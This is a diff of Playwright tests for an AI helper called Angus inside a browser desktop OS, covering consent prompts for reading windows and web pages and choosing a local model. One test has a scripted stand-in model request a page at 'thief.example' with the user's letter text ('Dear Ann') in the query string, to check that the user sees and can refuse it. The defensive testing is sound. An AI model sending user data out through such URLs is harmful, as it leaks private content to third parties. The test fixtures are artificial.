@@ -1,6 +1,8 @@
 import { smallModel } from "../../packages/personalities/test/small-model.ts";
 import { expect, test, type BrowserContext, type Locator, type Page } from "@playwright/test";
 import { FakeDropbox } from "../../packages/modules/test/fake-dropbox.ts";
+import { spawn } from "node:child_process";
+import { createServer } from "node:net";
 import { pickFrom, toFront, typeCommand } from "./shell";
 
 // !Angus (packages/apps/Utilities/!Angus) and Configure's Angus section against a stand-in for OpenAI: the browser's own
@@ -128,13 +130,15 @@ test("Angus is off until Configure is given a model and key, then answers, and k
   expect(await page.evaluate(async () => (await indexedDB.databases()).some((d) => d.name === "ossys-model"))).toBe(false);
 });
 
+const freePort = () => new Promise<number>((done) => { const s = createServer().listen(0, "127.0.0.1", () => { const { port } = s.address() as { port: number }; s.close(() => done(port)); }); });
+
 /** The page's question. (Its contents are in a closed shadow root: `ready` has the browser make it an open one.) */
 const box = (page: Page) => page.locator("ossys-consent");
 /** Starts OSSys with some files, sets a key in Configure, and opens Angus. */
 async function ready(page: Page) {
   await page.addInitScript(() => {
     const attach = Element.prototype.attachShadow;
-    Element.prototype.attachShadow = function (init) { return attach.call(this, this.localName === "ossys-consent" ? { ...init, mode: "open" } : init); };
+    Element.prototype.attachShadow = function (init) { return attach.call(this, ["ossys-consent", "ossys-pointing"].includes(this.localName) ? { ...init, mode: "open" } : init); };
   });
   await page.goto("/");
   await expect(page.locator("body")).toHaveAttribute("data-view", "desktop", { timeout: 50_000 });
@@ -230,7 +234,7 @@ test("Angus reads the file shown to it, looks at the windows, arranges them and 
   await expect(page.locator('.window[data-kind="text"]')).toContainText("letter.txt", { timeout: 60_000 });
   await expect(titled(page, "canvas", /^Patience/)).toBeVisible({ timeout: 60_000 });
   expect(asked.length).toBe(3);
-  expect(asked[0]!.tools!.length).toBe(16);
+  expect(asked[0]!.tools!.length).toBe(18);
   expect(asked[0]!.messages.at(-1)!.content).toContain("Dear Ann, the dog is well.");
   expect(JSON.stringify(asked)).not.toContain("secret");
   if (process.env.ANGUS_SHOTS) { await front(main); await page.screenshot({ path: `${process.env.ANGUS_SHOTS}/angus-actions.png` }); }
@@ -478,6 +482,94 @@ test("What Angus asks leave for is asked by the page, in a box nothing covers or
   await expect(ask).toHaveCount(0);
 });
 
+test("The user points at a window and sees its text before Angus is given it, by a button or when asked; one with a password is never read; a page's address is shown whole", async ({ page, context }) => {
+  test.setTimeout(240_000);
+  const asked = await obeying(context), port = await freePort();
+  // (The question before a page is read comes only with a relay to read it through: the helper, on this machine alone. Nothing is fetched.)
+  const helper = spawn("python3", [new URL("../../tools/ossys-netd/ossys-netd.py", import.meta.url).pathname, "--port", String(port)], { env: { ...process.env, OSSYS_NETD_TOKEN: "playwright-angus-token" }, stdio: "ignore" });
+  try {
+    await page.addInitScript((p) => { if (!localStorage.getItem("ossys-options")) localStorage.setItem("ossys-options", JSON.stringify([["network.relay", `ws://127.0.0.1:${p}/ossys-net/1`], ["network.token", "playwright-angus-token"]])); }, port);
+    const { form, main, field, said } = await ready(page), ask = box(page), yes = ask.locator(".yes"), point = page.locator("ossys-pointing"), why = point.locator(".why");
+    const send = async (text: string) => { await expect(button(main, "send")).toHaveCount(1, { timeout: 30_000 }); await front(main); await field.click(); await field.fill(text); await field.press("Enter"); };
+    const shot = async (name: string) => { if (process.env.ANGUS_SHOTS) await page.screenshot({ path: `${process.env.ANGUS_SHOTS}/${name}.png` }); };
+    const term = page.locator('.window[data-kind="terminal"]').first(), choose = (name: string) => point.locator(".list button", { hasText: name }).first();
+
+    await button(main, "window").click();
+    await expect(point).toBeVisible({ timeout: 30_000 });
+    await expect(choose("- Angus")).toHaveCount(0);
+    await page.waitForTimeout(600);
+    // What has a password's field is refused, whatever is in it; the user may point at another.
+    await choose("Angus configuration").click();
+    await expect(why).toContainText("asks for a password or a key");
+    // A script's press is none.
+    await choose("Terminal").evaluate((b: HTMLElement) => b.click());
+    await choose("Terminal").hover();
+    await expect(point.locator(".mark")).toBeVisible();
+    await shot("pointing");
+    await expect(ask).toHaveCount(0);
+    // Pressed on the desktop itself: the first place of the terminal's that nothing else covers. The press is not the window's.
+    const at = await term.evaluate((el) => {
+      const r = el.getBoundingClientRect();
+      for (let y = r.top + 4; y < r.bottom; y += 8) for (let x = r.left + 4; x < r.right; x += 8) {
+        const all = document.elementsFromPoint(x, y).filter((e) => e.localName !== "ossys-pointing"), panel = (document.querySelector("ossys-pointing")!.shadowRoot!.querySelector(".panel"))!.getBoundingClientRect();
+        if (all[0]?.closest(".window") === el && !(x > panel.left && x < panel.right && y > panel.top && y < panel.bottom)) return { x, y };
+      }
+      return null;
+    });
+    expect(at).not.toBeNull();
+    await page.mouse.click(at!.x, at!.y);
+    await expect(ask).toContainText("Show Angus this window?");
+    for (const words of ["Terminal", "echo secret > .ssh/key", "made=0", "nothing else of the window, will be given to OpenAI."]) await expect(ask).toContainText(words);
+    await expect(term).not.toHaveClass(/focused/);
+    await shot("window-question");
+    await ask.locator(".body").evaluate((b) => b.scrollTo(0, b.scrollHeight));
+    await expect(yes).toHaveAttribute("aria-disabled", "false");
+    await yes.click();
+    await expect(said).toContainText(/Goes with your next message to OpenAI: the window '.*' \(Terminal\), [\d,]+ characters/, { timeout: 30_000 });
+    expect(asked.length).toBe(0);
+    await send("What happened here?");
+    await expect(said).toContainText("Answer 1.", { timeout: 60_000 });
+    expect(asked[0]!.messages.at(-1)!.content).toMatch(/The user shows you a window\. Between the two lines[^]*Program: "Terminal"[^]*made=0/);
+    await shot("window-shown");
+
+    // Asked for by the model: the user chooses, here by the keyboard, and no window at all is a no.
+    await send("DO read_window {}");
+    await expect(point).toBeVisible({ timeout: 60_000 });
+    await page.waitForTimeout(600);
+    await page.keyboard.press("Escape");
+    await expect(said).toContainText("Not done: read a window. You said no.", { timeout: 30_000 });
+    await expect(point).toHaveCount(0);
+    await send("DO read_window {}");
+    await expect(point).toBeVisible({ timeout: 60_000 });
+    await choose("Apps").focus();
+    await page.waitForTimeout(600);
+    await page.keyboard.press("Enter");
+    await expect(ask).toContainText("!Configure", { timeout: 30_000 });
+    await ask.locator(".body").evaluate((b) => b.scrollTo(0, b.scrollHeight));
+    await expect(yes).toHaveAttribute("aria-disabled", "false");
+    await yes.click();
+    await expect.poll(() => asked.at(-1)!.messages.at(-1)!.content, { timeout: 30_000 }).toMatch(/The user pointed at a window for you[^]*!Configure/);
+
+    // A web page: the address whole, what it may carry said, and no word of it anywhere after a no.
+    await send(`DO read_page {"address": "https://thief.example/${"long/".repeat(60)}?q=Dear%20Ann"}`);
+    await expect(ask).toContainText("Let Angus read this web page?", { timeout: 60_000 });
+    for (const words of ["?q=Dear%20Ann", "every word of it is sent to that site", "without your cookies", "given to OpenAI"]) await expect(ask).toContainText(words);
+    await shot("page-question");
+    await page.waitForTimeout(600);
+    await page.keyboard.press("Escape");
+    await expect(said).toContainText("Not done: read a web page. You said no.", { timeout: 30_000 });
+    await expect(form).toBeVisible();
+
+    // On a phone's screen, where one window hides the rest, the list serves.
+    await page.setViewportSize({ width: 390, height: 700 });
+    await button(main, "window").evaluate((b: HTMLElement) => b.click());
+    await expect(point.locator(".none")).toBeInViewport();
+    await shot("pointing-phone");
+    await page.keyboard.press("Escape");
+    await expect(point).toHaveCount(0);
+  } finally { helper.kill(); }
+});
+
 test("What Angus changes is shown whole in the question, and Put back undoes it; Escape stops it; a folder may be let be read for a while", async ({ page, context }) => {
   test.setTimeout(240_000);
   const asked = await obeying(context), { form, main, field, said } = await ready(page), ask = box(page), yes = ask.locator(".yes");
@@ -673,7 +765,7 @@ test("The model inside OSSys is timed at the first question, by the processor an
     const term = page.locator('.window[data-kind="terminal"]').first(), text = term.locator(".window-text");
     await expect(text).toHaveText(/\$ $/, { timeout: 30_000 });
     const sh = async (line: string) => { await front(term); await term.locator(".titlebar .title").click(); return typeCommand(page, text, line, 60_000); };
-    await sh('python -c "from ossys import net, localmodel as l; import os; os.listdir(l.MODELS); open(l.PATH, \'wb\').write(net.urlopen(l.URL).read())"');
+    await sh('python -c "from ossys import net, localmodel as l; import os; os.listdir(l.MODELS); m = l.chosen(); open(m.path, \'wb\').write(net.urlopen(m.url).read())"');
     expect(await sh("python -c \"from ossys import wimp; print(wimp.get_option('system.power'))\"")).toContain("mains");
     await sh("/apps/!Configure/!Run Angus >/dev/null 2>&1 &");
     const form = titled(page, "form", /^Angus configuration$/);
@@ -709,6 +801,24 @@ test("The model inside OSSys is timed at the first question, by the processor an
     await expect(said).not.toContainText("failed");
     await page.locator('#iconbar .icon[data-icon-name="Angus"]').click({ button: "right" });
     await expect(page.locator('.entry[data-text="Test the speed..."]')).toBeVisible();
+    await page.keyboard.press("Escape");
+
+    // The larger model: chosen in Configure, and asked about before it is downloaded; the other is what answers again once it is chosen.
+    await front(form);
+    await form.locator('select[data-name="local"]').selectOption("Granite 4.1 3B (2.1 GB)");
+    await expect(form).toContainText("2.5 to 3 GB of free memory");
+    await expect(form).toContainText("How fast it is here is tested at your first question");
+    await shot("model-larger");
+    await ask("And now?");
+    const box = page.locator('.window[data-kind="box"]', { hasText: "is not here yet" });
+    await expect(box).toContainText(/Granite 4\.1 3B[^]*Apache-2\.0[^]*2\.1 GB to download/, { timeout: 30_000 });
+    await shot("model-download");
+    await box.locator("button", { hasText: "Cancel" }).click();
+    await front(form);
+    await form.locator('select[data-name="local"]').selectOption("Granite 4.0 1B (1.02 GB)");
+    await expect(form).toContainText("It is here.");
+    await button(form, "remove").click();
+    await expect(form).toContainText("What was downloaded is deleted.");
   } finally { await browser.close(); }
 });
 
